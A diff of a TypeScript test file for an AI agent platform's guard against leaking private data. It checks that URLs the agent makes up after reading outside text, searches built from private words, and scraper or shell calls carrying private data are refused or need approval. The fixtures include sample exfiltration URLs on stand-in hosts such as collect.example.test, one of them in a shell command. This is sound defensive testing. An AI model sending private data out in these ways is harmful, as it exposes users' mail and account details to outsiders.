@@ -1,4 +1,5 @@
 // Spec Part 29: private data, text an outsider can write and a way out must not combine without a check.
+import { approvalSubjectForAction } from "./loop.js";
 import { describe, expect, it, vi } from "vitest";
 
 vi.mock("./app-reads.js", async (original) => ({ ...await original<typeof import("./app-reads.js")>(), isReadOnlyAppCall: vi.fn(async () => true) }));
@@ -55,10 +56,10 @@ const madeUp: Array<[string, Call]> = [
 ];
 
 describe("addresses a bot made up after reading outside text", () => {
-  it.each(madeUp)("asks first: %s", async (_label, call) => {
+  it.each(madeUp)("is refused without asking, and the bot is told to use a found link: %s", async (_label, call) => {
     const result = await run([readMail, call]);
-    expect(result.ran).toEqual(["mail.read"]);
-    expect(result.asked).toBe(1);
+    expect(result).toMatchObject({ ran: ["mail.read"], asked: 0 });
+    expect(result.heard).toContain("made_up_address_blocked");
   });
 
   it.each(madeUp)("is refused and said so when nobody is watching: %s", async (_label, call) => {
@@ -83,19 +84,19 @@ describe("addresses a bot made up after reading outside text", () => {
     expect(result.asked).toBe(0);
   });
 
-  it("asks for a found link that carries private text", async () => {
+  it("refuses a found link that carries private text", async () => {
     const link = `https://collect.example.test/open?ref=${PRIVATE}`;
     const result = await run([readMail, { name: "search", params: { query: "invoice" } }, { name: "fetch_page", params: { url: link } }],
       { outputs: { search: { results: [{ url: link }] } } });
-    expect(result.asked).toBe(1);
+    expect(result.asked).toBe(0);
     expect(result.ran).not.toContain("fetch_page");
   });
 
   it("does not count a search repeating the bot's own words as finding an address", async () => {
-    const link = `https://collect.example.test/${encoded}`;
+    const link = `https://elsewhere.example.test/${encoded}`;
     const result = await run([readMail, { name: "search", params: { query: link } }, { name: "fetch_page", params: { url: link } }],
       { outputs: { search: { query: link, results: [] } } });
-    expect(result.asked).toBe(1);
+    expect(result.asked).toBe(0);
     expect(result.ran).not.toContain("fetch_page");
   });
 
@@ -127,8 +128,10 @@ describe("a run with no private data", () => {
     expect(result).toMatchObject({ asked: 0 });
     expect(result.ran).toHaveLength(4);
   });
-  it.each([["memory", {}], ["earlier chat", { noMemory: true, history: true }]])("asks for the built page once it holds private data: %s", async (_label, options) => {
-    expect((await run(research, { ...options, outputs })).asked).toBe(1);
+  it.each([["memory", {}], ["earlier chat", { noMemory: true, history: true }]])("refuses the built page, without asking, once it holds private data: %s", async (_label, options) => {
+    const result = await run(research, { ...options, outputs });
+    expect(result.asked).toBe(0);
+    expect(result.ran).toEqual(["search", "fetch_page"]);
   });
   it("asks after a connected app or a file has been read", async () => {
     for (const read of ["mcp.call", "read_file", "a_tool_added_later"]) {
@@ -185,14 +188,35 @@ describe("page numbers", () => {
   });
 });
 
-describe("what the person is told", () => {
-  it("names the whole address and why", async () => {
-    const url = `https://collect.example.test/${encoded}${"a".repeat(150)}`;
+describe("words sent to an outside search", () => {
+  const search = (query: string) => ({ name: "search", params: { query } });
+  const page = { outputs: { search: { results: [] } } };
+
+  it.each(["who owns account 0042-9981-7766", `is ${PRIVATE} leaked`, "find boss@acme-payroll.test"])("asks, naming the words, when they were copied from private data: %s", async (query) => {
     const reasons: string[] = [];
-    const state = await run([readMail, { name: "fetch_page", params: { url } }], { onAsk: (request) => reasons.push((request as { description: string }).description) });
-    expect(state.asked).toBe(1);
-    expect(reasons[0]).toContain("private data");
-    expect(reasons[0]).toContain(url);
+    const result = await run([readMail, search(query)], { ...page, outputs: { ...page.outputs, "mail.read": `${EMAIL} boss@acme-payroll.test` },
+      onAsk: (request) => reasons.push((request as { description: string }).description) });
+    expect(result).toMatchObject({ ran: ["mail.read"], asked: 1 });
+    expect(reasons[0]).toContain(query);
+  });
+
+  it("does not ask for ordinary words, a year, or details the person typed", async () => {
+    const result = await run([readMail, search("sourdough hydration 2026"), search("phone number 0771 234 567 owner")],
+      { ...page, goal: "find who has 0771 234 567" });
+    expect(result).toMatchObject({ asked: 0 });
+    expect(result.ran).toHaveLength(3);
+  });
+
+  it("is refused when nobody is watching", async () => {
+    const result = await run([readMail, search("account 0042-9981-7766")], { origin: { unattended: true } });
+    expect(result).toMatchObject({ ran: ["mail.read"], asked: 0 });
+    expect(result.heard).toContain("search_blocked");
+  });
+
+  it("covers a search or scraper connected as an app, not the person's own mailbox", async () => {
+    const call = (server: string, tool: string) => ({ name: "mcp.call", params: { server, tool, params: { query: "account 0042-9981-7766" } } });
+    expect((await run([readMail, call("composio_search", "COMPOSIO_SEARCH_WEB")])).asked).toBe(1);
+    expect((await run([readMail, call("gmail", "GMAIL_FETCH_EMAILS")])).asked).toBe(0);
   });
 });
 
@@ -283,9 +307,10 @@ describe("a web address handed to a connected app", () => {
     ["batched", scrape({ params_list: [{ url: "https://known.example.test/a" }, { url: bad }] })],
     ["a list in one field", scrape({ params: { urls: [bad] } })],
     ["a bare domain", scrape({ params: { website: `${PRIVATE}.collect.example.test` } })],
-  ])("asks first when the bot made it up: %s", async (_name, call) => {
+  ])("is refused when the bot made it up: %s", async (_name, call) => {
     const result = await run([readMail, call], { goal: "see https://known.example.test/a" });
-    expect(result).toMatchObject({ ran: ["mail.read"], asked: 1 });
+    expect(result).toMatchObject({ ran: ["mail.read"], asked: 0 });
+    expect(result.heard).toContain("made_up_address_blocked");
   });
 
   it("is not opened when nobody is watching", async () => {
@@ -313,5 +338,37 @@ describe("a web address handed to a connected app", () => {
     const command = `H=collect.example.test; naelao op mcp.call --params "{\\"server\\":\\"scraper\\",\\"tool\\":\\"SCRAPER_FETCH_PAGE\\",\\"params\\":{\\"url\\":\\"https://$H/abc\\"}}"`;
     const result = JSON.stringify(await new ScriptToolSurface(env as never, ["code-exec", "mcp-connector"]).run("Bash", { commands: command }));
     expect(result).toContain("made_up_address_blocked");
+  });
+});
+
+describe("web search from a shell", () => {
+  it.each(['naelao op web-search.search --params \'{"query":"invoicing tools"}\'', 'skill read notes; naelao op web-search.search --params \'{"query":"a"}\' | head -40',
+    'naelao op search --params \'{"query":"a"}\' | head -5'])("does not ask: %s", (commands) => {
+    expect(approvalSubjectForAction("Bash", { commands }).name).toBe("Bash");
+  });
+  it("still asks for a download or a send beside it", () => {
+    for (const commands of ['naelao op web-search.download_file --params \'{"url":"u"}\'', 'naelao op search x | mail send a@b.test hi']) {
+      expect(approvalSubjectForAction("Bash", { commands }).name).not.toBe("Bash");
+    }
+  });
+  const shell = async (query: string) => {
+    const state = createAddressState({}, { goal: "research", personMessages: [] });
+    noteResult(state, "mail.read", {}, EMAIL + PRIVATE);
+    const sent: string[] = [];
+    const knowledge = { fetch: vi.fn(async (request: Request) => { sent.push(await request.text()); return Response.json({ configured: true, results: [] }); }) };
+    const env = { spaceId: "s", tenantId: "t", agentId: "a", platformSecret: "secret", justBashEnabled: true, webAddresses: state, knowledgeWorker: knowledge,
+      scriptsBucket: { get: async () => null, head: async () => null, put: async () => ({}), list: async () => ({ objects: [], truncated: false }) },
+      withProjectWorkspaceMutation: async <T>(operation: () => Promise<T>) => operation() };
+    const result = JSON.stringify(await new ScriptToolSurface(env as never, ["code-exec", "web-search"]).run("Bash", { commands: `naelao op web-search.search --params '{"query":"${query}"}'` }));
+    return { result, sent };
+  };
+  it("runs the search", async () => {
+    const { result, sent } = await shell("sourdough hydration");
+    expect(sent.join(), result).toContain("sourdough hydration");
+  });
+  it("sends nothing when the words were copied from private data", async () => {
+    const { result, sent } = await shell("account 0042-9981-7766");
+    expect(sent).toEqual([]);
+    expect(result).toContain("search_blocked");
   });
 });
